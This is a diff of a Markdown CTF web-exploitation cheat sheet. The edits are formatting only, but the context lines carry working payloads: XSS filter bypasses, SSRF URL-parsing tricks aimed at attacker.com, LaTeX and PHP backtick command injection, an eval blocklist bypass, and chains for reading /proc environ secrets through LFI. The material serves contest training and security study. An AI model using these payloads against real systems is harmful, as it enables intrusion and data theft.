@@ -109,6 +109,7 @@ See [server-side-exec.md](server-side-exec.md) for PHP preg_replace /e RCE and P
 ```
 
 Filter bypass: hex `\x3cscript\x3e`, entities `&#60;script&#62;`, case mixing `<ScRiPt>`, event handlers.
+
 - **XSS dot-filter bypass:** Decimal IP (`1558071511` = `92.123.45.67`) eliminates dots from URLs. JavaScript bracket notation (`document["cookie"]`) replaces dot property access. See [client-side-advanced.md](client-side-advanced.md#xss-dot-filter-bypass-via-decimal-ip-and-bracket-notation-33c3-ctf-2016).
 - **Cross-origin cookie XSS:** Set cookie with `domain=.parent.tld` from one subdomain to inject XSS payload rendered on a sibling subdomain. See [client-side-advanced.md](client-side-advanced.md#cross-origin-xss-via-shared-parent-domain-cookie-injection-0ctf-2017).
 - **AngularJS 1.x sandbox escape:** Override `String.prototype.charAt` with `trim` to bypass AngularJS expression sandbox, then `$eval` arbitrary JS. See [client-side.md](client-side.md#angularjs-1x-sandbox-escape-via-charattrim-override-google-ctf-2017).
@@ -132,6 +133,7 @@ JSONP endpoint (`?callback=func`) wraps sensitive data in a function call. Load 
 **Windows 8.3 short filename bypass:** `FILEFO~1.EXT` short names bypass path filters that check the long filename. See [server-side-advanced-2.md](server-side-advanced-2.md#windows-83-short-filename-path-traversal-bypass-tokyo-westerns-2016).
 
 **URL parse_url @ bypass:** `http://valid@attacker.com/` -- PHP `parse_url()` extracts `attacker.com` as host, bypassing domain checks. See [server-side-advanced-2.md](server-side-advanced-2.md#url-parseurl-symbol-bypass-ekoparty-ctf-2016).
+
 - **SSRF double-@ parse discrepancy:** `http://x:x@127.0.0.1:80@allowed.host/path` — `parse_url()` sees `allowed.host`, curl connects to `127.0.0.1`. Distinct from single-@ bypass. See [server-side-advanced-2.md](server-side-advanced-2.md#ssrf-via-parseurlcurl-url-parsing-discrepancy-33c3-ctf-2016).
 
 **/dev/fd symlink bypass:** When `/proc` is blacklisted, use `/dev/fd/../environ` -- `/dev/fd` symlinks to `/proc/self/fd`, so `../` reaches `/proc/self/`. See [server-side-advanced.md](server-side-advanced.md#devfd-symlink-to-bypass-proc-filter-google-ctf-2017).
@@ -186,7 +188,7 @@ Python `str.format()` allows dot-notation attribute traversal (`{0.attr.subattr}
 127.0.0.1.nip.io, 2130706433, 0x7f000001
 ```
 
-DNS rebinding for TOCTOU: https://lock.cmpxchg8b.com/rebinder.html
+DNS rebinding for TOCTOU: <https://lock.cmpxchg8b.com/rebinder.html>
 
 **Host header SSRF:** Server builds internal request URL from `Host` header (e.g., `http.Get("http://" + request.Host + "/validate")`). Set Host to attacker domain → validation request goes to attacker server. See [server-side.md](server-side.md#host-header-ssrf-mireactf).
 
@@ -236,6 +238,7 @@ See [server-side.md](server-side.md#php-file-inclusion-phpfilter) for filter cha
 **JS `eval` blocklist bypass:** `row['con'+'structor']['con'+'structor']('return this')()`
 **PHP deserialization:** Craft serialized object in cookie → LFI/RCE
 **LaTeX injection:** `\input{|"cat /flag.txt"}` — shell command via pipe syntax in PDF generation services. `\@@input"/etc/passwd"` for file reads without shell.
+
 - **LaTeX restricted write18 bypass:** When `write18` is restricted, `mpost -ini "-tex=bash -c (cmd)" file.mp` uses mpost's whitelisted status to execute arbitrary commands. `${IFS}` replaces spaces. See [server-side-advanced-2.md](server-side-advanced-2.md#latex-rce-via-mpost-restricted-write18-bypass-33c3-ctf-2016).
 
 **PHP backtick eval (character limit):** `` echo`cat *`; `` -- PHP backticks = `shell_exec()`, fits RCE in as few as 8 chars. Use `` `$_GET[0]`; `` to move payload to URL parameter. See [server-side-exec.md](server-side-exec.md#php-backtick-eval-under-character-limit-easyctf-2017).
@@ -316,6 +319,7 @@ See [server-side-exec.md](server-side-exec.md) and [server-side-exec-2.md](serve
 **0xClinic chain:** Password inference → path traversal + ReDoS oracle (leak secrets from `/proc/1/environ`) → CRLF injection (CSP bypass + cache poisoning + XSS) → urllib scheme bypass (SSRF) → `.so` write via path traversal → RCE
 
 **Key chaining insights:**
+
 - Path traversal + any file-reading primitive → leak `/proc/*/environ`, `/proc/*/cmdline`
 - CRLF in headers → CSP bypass + cache poisoning + XSS in one shot
 - Arbitrary file write in Python → `.so` hijacking or `.pyc` overwrite for RCE
@@ -486,6 +490,7 @@ Files: `/flag.txt`, `/flag`, `/app/flag.txt`, `/home/*/flag*`. Env: `/proc/self/
 When you have LFI (Local File Inclusion) that lets you read application source code, **stop brute-forcing paths** and switch to source-code-driven route extraction. This is faster, more accurate, and avoids wasting turns on 404s.
 
 **Step 1: Map the include tree**
+
 ```bash
 # Read entry point (index.php / app.py / server.js)
 # Extract all require/include/import statements
@@ -495,6 +500,7 @@ grep -oP "include(_once)?\s*['\"]([^'\"]+)['\"]" dashboard.php
 ```
 
 **Step 2: Extract all routes/endpoints from source**
+
 ```bash
 # PHP: grep for routing patterns
 grep -rn 'header.*Location\|action.*=\|POST\|GET\|ajax\|fetch(' *.php
@@ -507,6 +513,7 @@ grep -oP "action=['\"]([^'\"]+)['\"]" dashboard.php
 ```
 
 **Step 3: Identify hidden parameters**
+
 ```bash
 # Find action/operation switches inside PHP files
 grep -n 'switch.*action\|if.*action.*==\|case.*approve\|case.*delete' *.php
@@ -517,8 +524,9 @@ grep -n 'switch.*action\|if.*action.*==\|case.*approve\|case.*delete' *.php
 **Key insight:** In PHP apps especially, a single file (dashboard.php) often handles 5+ different actions via `$_POST['action']` or `$_GET['do']` switch statements. These are invisible to directory brute-forcing. Only source code analysis reveals them.
 
 **Common patterns to search for:**
+
 | Language | Pattern | Reveals |
-|----------|---------|---------|
+| ---------- | --------- | --------- |
 | PHP | `$_POST['action']`, `switch($action)` | Hidden same-page actions |
 | PHP | `require_once`, `include` | Hidden files in include chain |
 | Python/Flask | `@app.route`, `url_for` | All registered routes |
